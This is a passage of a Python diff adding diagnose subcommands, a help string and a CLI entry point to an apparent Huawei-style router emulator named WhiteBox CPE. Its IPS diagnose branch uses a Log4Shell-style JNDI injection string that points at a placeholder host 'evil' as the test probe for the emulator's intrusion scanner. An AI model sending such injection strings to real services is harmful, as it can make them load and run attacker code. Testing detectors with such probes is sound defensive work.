+                n.engine.ifit_rotate(name)
+            n.save()
+            inst = n.engine.ifit[name]
+            return f"IFIT {name} tx {inst.tx} rx {inst.rx} loss {n.engine.ifit_loss(name)} color {inst.color}"
+        if len(parts) >= 3 and parts[1] == "ipsec":
+            prop = parts[-1]
+            raw = n.engine.esp_protect(prop, b"cpe-packet-payload")
+            back = n.engine.esp_unprotect(prop, raw)
+            return f"ESP roundtrip ok={back == b'cpe-packet-payload'} bytes {len(raw)} mode-byte {raw[0]}"
+        if len(parts) >= 2 and parts[1] == "acl":
+            acl = parts[3] if len(parts) > 3 else parts[2]
+            pkt = {"src": "10.1.1.10", "dst": "10.9.0.10", "proto": "tcp", "dport": "80"}
+            return f"ACL {acl} -> {n.engine.match_acl(acl, pkt)}"
+        if len(parts) >= 2 and parts[1] == "nat66":
+            src = parts[parts.index("src") + 1]
+            dst = parts[parts.index("dst") + 1]
+            return "translate " + str(n.engine.translate_nat66(src, dst))
+        if len(parts) >= 2 and parts[1] == "ztna":
+            user, score, dest = parts[2], int(parts[3]), parts[4] if len(parts) > 4 else "any"
+            return n.engine.ztna_eval(user, score, dest)
+        if len(parts) >= 2 and parts[1] == "alg":
+            sample = {
+                "ftp": b"PORT 10,1,1,10,0,80\r\n",
+                "dns": b"\x00\x01\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00",
+                "sip": b"INVITE sip:bob@example SIP/2.0\r\n",
+                "rtsp": b"DESCRIBE rtsp://cam/1 RTSP/1.0\r\n",
+                "h323": b"\x03\x00\x00\x10H323",
+                "netbios": b"NetBIOS name",
+                "msn": b"MSNP1",
+                "pptp": b"\x00\x01PPTP",
+                "rsh": b"\x02rsh",
+                "sqlnet": b"(DESCRIPTION=(ADDRESS=(PROTOCOL=TCP)))",
+            }.get(parts[2], b"")
+            kind = n.engine.alg_detect(sample)
+            extra = ""
+            if parts[2] == "ftp":
+                extra = " rewrite " + n.engine.alg_rewrite_ftp_port("PORT", "198.51.100.10", 2000).strip()
+            return f"alg {kind}{extra}"
+        if len(parts) >= 2 and parts[1] == "ips":
+            n.enable_ips()
+            payload = parts[-1].encode() if len(parts) > 3 else b"probe ${jndi:ldap://evil/a}"
+            hit = n.engine.scan(payload)
+            n.save()
+            return json.dumps(hit or {"action": "permit"}, ensure_ascii=False)
+        return "Error: diagnose 用法见文档"
+
+    def _help(self) -> str:
+        return (
+            "system-view | interface GE0/0/x | ip route-static | ipv6 route-static | "
+            "ospf | bgp | isis | acl | segment-routing ipv6 | bfd | display ..."
+        )
+
+
+def attach(name: str) -> Shell:
+    root = Path("/var/lib/whitebox") / name
+    runtime = json.loads((root / "runtime.json").read_text(encoding="utf-8"))
+    # 命令进程通常在宿主机，IP 配置要进网元 netns；容器内 netns 为空。
+    inside = os.environ.get("NE_INSIDE") == "1" or os.environ.get("NE_IN_CONTAINER") == "1"
+    netns = None if inside else runtime.get("netns")
+    profile = load_profile(runtime["profile"])
+    backend = LiveBackend(netns, runtime["frr"], runtime["vpp_sock"])
+    node = Node(profile, backend, str(root))
+    node.load()
+    return Shell(node)
+
+
+def main(argv: list[str] | None = None) -> int:
+    parser = argparse.ArgumentParser(description="数联 CPE 华为风格 CLI")
+    parser.add_argument("--name", default=os.environ.get("NE_NAME", "cpe-routing"))
+    parser.add_argument("-c", dest="cmds", action="append", default=[])
+    parser.add_argument("-f", dest="file")
+    args = parser.parse_args(argv)
+    shell = attach(args.name)
+    lines: list[str] = []
+    if args.file:
+        lines.extend(Path(args.file).read_text(encoding="utf-8").splitlines())
+    lines.extend(args.cmds)
+    if lines:
+        text = shell.run_lines(lines)
+        if text:
+            print(text)
+        return 0
+    if sys.stdin.isatty():
+        print("WhiteBox CPE. Enter system-view to configure. quit to leave.")
+        while True:
+            try:
+                line = input(shell.prompt() + " ")
+            except EOFError:
+                print()
+                return 0
+            text = shell.execute(line.strip())
+            if text == "__EXIT__":
+                return 0
+            if text:
+                print(text)
+    else:
+        text = shell.run_lines(sys.stdin.read().splitlines())
+        if text:
+            print(text)
+    return 0
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())
